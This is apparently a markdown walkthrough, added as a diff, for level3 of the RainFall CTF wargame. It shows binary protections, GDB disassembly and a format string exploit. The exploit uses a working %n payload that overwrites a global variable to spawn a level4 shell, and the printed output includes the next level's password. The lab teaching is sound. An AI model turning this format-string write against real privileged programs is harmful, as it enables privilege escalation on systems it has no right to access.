@@ -1,0 +1,204 @@
+# Walkthrough Level3
+
+## Introduction
+Level3 takes a sharp turn from the buffer overflow path. The vulnerability this time is a **format string bug** — a different class of memory corruption that lets us write arbitrary values to arbitrary addresses by manipulating `printf`'s own output machinery.
+
+
+## Security Checks
+The binary's defenses are as absent here as in previous levels:
+
+```bash
+level3@RainFall:~$ checksec --file level3 
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level3
+```
+**Key observations:**
+```
+> **No RELRO** : GOT entries are fully writable.
+
+> **No stack canary** : Return addresses sit unguarded on the stack.
+
+> **NX disabled** : Stack memory is executable.
+
+> **No PIE** : All binary addresses are fixed and predictable.
+```
+### Analyzing `level3`
+
+```
+-rwsr-s---+ 1 level4 users 5366 Mar  6  2016 level3
+```
+
+SUID and SGID are set. Exploiting this binary promotes us to `level4`.
+
+## Debugging
+### Simple run
+```
+level3@RainFall:~$ ./level3 
+helloworld
+helloworld
+
+```
+The program reads from stdin and echoes back its input — identical surface behavior to Level2.
+
+### With GDB (peda)
+```bash
+gdb level3
+   
+disassemble main   
+```
+**Output:** 
+``` output
+Dump of assembler code for function main:
+   0x0804851a <+0>:	push   ebp
+   0x0804851b <+1>:	mov    ebp,esp
+   0x0804851d <+3>:	and    esp,0xfffffff0
+   0x08048520 <+6>:	call   0x80484a4 <v>
+   0x08048525 <+11>:	leave  
+   0x08048526 <+12>:	ret    
+End of assembler dump.
+```
+Again, `main` immediately calls another function — this time `v`. Let's dissect it:
+```gdb
+disassemble v
+```
+``` output
+Dump of assembler code for function v:
+   0x080484a4 <+0>:	    push   ebp
+   0x080484a5 <+1>:	    mov    ebp,esp
+   0x080484a7 <+3>:	    sub    esp,0x218
+   0x080484ad <+9>:	    mov    eax,ds:0x8049860
+   0x080484b2 <+14>:	mov    DWORD PTR [esp+0x8],eax
+   0x080484b6 <+18>:	mov    DWORD PTR [esp+0x4],0x200
+   0x080484be <+26>:	lea    eax,[ebp-0x208]
+   0x080484c4 <+32>:	mov    DWORD PTR [esp],eax
+   0x080484c7 <+35>:	call   0x80483a0 <fgets@plt>
+   0x080484cc <+40>:	lea    eax,[ebp-0x208]
+   0x080484d2 <+46>:	mov    DWORD PTR [esp],eax
+   0x080484d5 <+49>:	call   0x8048390 <printf@plt>
+   0x080484da <+54>:	mov    eax,ds:0x804988c
+   0x080484df <+59>:	cmp    eax,0x40
+   0x080484e2 <+62>:	jne    0x8048518 <v+116>
+   0x080484e4 <+64>:	mov    eax,ds:0x8049880
+   0x080484e9 <+69>:	mov    edx,eax
+   0x080484eb <+71>:	mov    eax,0x8048600
+   0x080484f0 <+76>:	mov    DWORD PTR [esp+0xc],edx
+   0x080484f4 <+80>:	mov    DWORD PTR [esp+0x8],0xc
+   0x080484fc <+88>:	mov    DWORD PTR [esp+0x4],0x1
+   0x08048504 <+96>:	mov    DWORD PTR [esp],eax
+   0x08048507 <+99>:	call   0x80483b0 <fwrite@plt>
+   0x0804850c <+104>:	mov    DWORD PTR [esp],0x804860d
+   0x08048513 <+111>:	call   0x80483c0 <system@plt>
+   0x08048518 <+116>:	leave  
+   0x08048519 <+117>:	ret    
+End of assembler dump.
+```
+
+The critical logic is clear after analysis:
+
+At address:  
+```
+0x080484df <+59>: cmp eax, 0x40  // Compare eax with 64
+```
+If the comparison succeeds (eax == 64), execution reaches the block that loads `0x804860d` — a pointer to `/bin/sh` — and calls `system()`:  
+```
+0x0804850c <+104>: mov DWORD PTR [esp], 0x804860d  
+```
+```
+0x08048513 <+111>: call 0x80483c0 <system@plt>
+```
+This GDB session illustrates the condition in action:
+```gdb
+[-------------------------------------code-------------------------------------]
+   0x80484cc <v+40>:	lea    eax,[ebp-0x208]
+   0x80484d2 <v+46>:	mov    DWORD PTR [esp],eax
+   0x80484d5 <v+49>:	call   0x8048390 <printf@plt>
+=> 0x80484da <v+54>:	mov    eax,ds:0x804988c
+   0x80484df <v+59>:	cmp    eax,0x40
+   0x80484e2 <v+62>:	jne    0x8048518 <v+116>
+   0x80484e4 <v+64>:	mov    eax,ds:0x8049880
+   0x80484e9 <v+69>:	mov    edx,eax
+[------------------------------------------------------------------------------]
+Legend: code, data, rodata, value
+
+Breakpoint 1, 0x080484da in v ()
+gdb-peda$ x/x 0x804988c
+0x804988c <m>:	0x00000000
+gdb-peda$ set *0x804988c = 64
+gdb-peda$ ni
+
+[-------------------------------------code-------------------------------------]
+   0x80484d2 <v+46>:	mov    DWORD PTR [esp],eax
+   0x80484d5 <v+49>:	call   0x8048390 <printf@plt>
+   0x80484da <v+54>:	mov    eax,ds:0x804988c
+=> 0x80484df <v+59>:	cmp    eax,0x40
+   0x80484e2 <v+62>:	jne    0x8048518 <v+116>
+   0x80484e4 <v+64>:	mov    eax,ds:0x8049880
+   0x80484e9 <v+69>:	mov    edx,eax
+   0x80484eb <v+71>:	mov    eax,0x8048600
+[------------------------------------------------------------------------------]
+Legend: code, data, rodata, value
+0x080484df in v ()
+gdb-peda$ x/x 0x804988c
+0x804988c <m>:	0x00000040
+gdb-peda$ x/d 0x804988c
+0x804988c <m>:	64
+gdb-peda$ ni
+
+[-------------------------------------code-------------------------------------]
+   0x80484d5 <v+49>:	call   0x8048390 <printf@plt>
+   0x80484da <v+54>:	mov    eax,ds:0x804988c
+   0x80484df <v+59>:	cmp    eax,0x40
+=> 0x80484e2 <v+62>:	jne    0x8048518 <v+116>
+   0x80484e4 <v+64>:	mov    eax,ds:0x8049880
+   0x80484e9 <v+69>:	mov    edx,eax
+   0x80484eb <v+71>:	mov    eax,0x8048600
+   0x80484f0 <v+76>:	mov    DWORD PTR [esp+0xc],edx
+                                                               JUMP is NOT taken
+[------------------------------------------------------------------------------]
+Legend: code, data, rodata, value
+0x080484e2 in v ()
+gdb-peda$ x/d 0x804988c
+0x804988c <m>:	64
+gdb-peda$ ni
+[-------------------------------------code-------------------------------------]
+   0x80484da <v+54>:	mov    eax,ds:0x804988c
+   0x80484df <v+59>:	cmp    eax,0x40
+   0x80484e2 <v+62>:	jne    0x8048518 <v+116>
+=> 0x80484e4 <v+64>:	mov    eax,ds:0x8049880
+   0x80484e9 <v+69>:	mov    edx,eax
+   0x80484eb <v+71>:	mov    eax,0x8048600
+   0x80484f0 <v+76>:	mov    DWORD PTR [esp+0xc],edx
+   0x80484f4 <v+80>:	mov    DWORD PTR [esp+0x8],0xc
+
+Legend: code, data, rodata, value
+0x080484e4 in v ()
+```
+The goal is clear: we need to write the value `64` (`0x40`) into the global variable at `0x804988c`. Since `printf` is called with our input as the format string directly:  
+```
+0x080484d5 <+49>: call 0x8048390 <printf@plt>
+```
+We have a **format string vulnerability** to exploit. Let's verify it:
+```bash
+level3@RainFall:~$ (python -c 'print("%x %x %x")') | ./level3 
+200 b7fd1ac0 b7ff37d0
+```
+
+Stack values leak out — the vulnerability is confirmed.
+
+Now we inject the target address into the format string and locate which argument position it appears at:
+```bash
+(python -c 'print "\x8c\x98\x04\x08" + "%x "*4'; cat) | ./level3  
+200 b7fd1ac0 b7ff37d0 804988c  
+```
+The address lands at **position four** in the format argument list.
+
+Now we craft the write primitive. The `%n` specifier writes the number of characters printed so far into the pointed-to address. We need that value to be exactly **64** (`0x40`). The address itself contributes 4 bytes, so we pad with 60 more using `%60x`:
+```bash
+level3@RainFall:~$ (python -c 'print "\x8c\x98\x04\x08%60x%4$n"'; cat) | ./level3  
+                                                         200  
+Wait, what?!  
+whoami  
+level4  
+cat /home/user/level4/.pass  
+b209ea91ad69ef36f2cf0fcbbc24c739fd10464cf545b20bea8572ebdc3c36fa  
+```
